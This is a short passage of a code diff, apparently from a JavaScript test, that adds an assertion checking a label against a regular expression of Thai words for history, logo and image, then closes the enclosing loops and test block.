+      assert.match(info.label, /ประวัติ|โลโก้|ภาพ/, code + ' ' + k);
+    }
+  }
 });
